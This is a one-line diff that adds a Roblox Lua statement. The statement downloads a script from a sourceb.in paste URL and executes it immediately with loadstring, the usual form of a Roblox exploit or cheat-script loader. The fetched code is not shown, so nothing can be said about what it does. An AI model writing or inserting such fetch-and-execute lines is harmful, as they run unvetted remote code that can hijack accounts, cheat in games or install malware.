@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://cdn.sourceb.in/bins/ABxdWMY6Wj/0"))()
